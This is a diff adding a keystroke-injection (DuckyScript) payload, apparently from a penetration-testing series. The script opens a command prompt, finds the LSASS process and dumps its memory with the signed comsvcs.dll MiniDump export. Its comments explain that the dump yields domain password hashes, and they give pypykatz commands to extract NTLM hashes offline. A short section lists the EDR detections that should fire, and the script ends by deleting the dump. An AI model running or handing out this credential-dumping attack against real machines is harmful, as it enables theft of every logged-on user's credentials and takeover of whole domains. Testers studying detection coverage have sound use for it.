@@ -1,0 +1,62 @@
+REM ============================================================
+REM  09 LSASS MEMORY DUMP  -  expert
+REM ============================================================
+REM   What it proves: domain credentials can be taken out of RAM
+REM   after a single login, and the file lands on disk untouched.
+REM
+REM   ATTACKER VIEW: this is the step that turns one infected laptop
+REM   into a whole domain. LSASS holds password hashes for every
+REM   account that has logged on since boot. Grab the process memory,
+REM   parse it offline, and you have the admin account.
+REM
+REM   comsvcs.dll is a signed Windows DLL with a MiniDump export.
+REM   Using it means no tool download, no unsigned binary - one
+REM   rundll32 line.
+REM
+REM   REQUIRES ADMIN. If the target user is not an administrator,
+REM   combine with script 08 first.
+REM
+REM   THE PARSE HAPPENS ELSEWHERE. The dump is written to disk and
+REM   read on your own machine with pypykatz or mimikatz. Nothing in
+REM   this script touches the credentials - it only copies memory.
+REM ============================================================
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING cmd
+DELAY 500
+ENTER
+DELAY 900
+
+REM get the PID of the process that holds the hashes
+STRINGLN for /f "tokens=2 delims=," %i in ('tasklist /fi "imagename eq lsass.exe" /fo csv /nh') do set LS=%i
+DELAY 900
+
+STRINGLN echo dumping PID %LS%
+DELAY 400
+
+REM the dump itself - signed binary, no download
+STRINGLN rundll32 C:\windows\System32\comsvcs.dll, MiniDump %LS% C:\Windows\Temp\vajra.dmp full
+DELAY 4000
+
+REM ------------------------------------------------------------
+REM   READ IT ON YOUR OWN MACHINE, NEVER HERE:
+REM       pip install pypykatz
+REM       pypykatz lsa minidump vajra.dmp
+REM   You will get NTLM hashes for every logged-on user.
+REM ------------------------------------------------------------
+
+REM ------------------------------------------------------------
+REM   DETECTION THAT SHOULD HAVE FIRED (check the client's EDR)
+REM   - rundll32.exe accessing lsass.exe  -> Defender "Credential
+REM     Access" rule, ASR rule; usually blocked on modern Win11
+REM   - a .dmp file over 100 MB in Temp
+REM   If neither fired, that is the finding worth writing down.
+REM
+REM   CLEAN UP:
+REM   ------------------------------------------------------------
+DELAY 500
+STRINGLN del /f /q C:\Windows\Temp\vajra.dmp
+DELAY 600
+STRINGLN exit
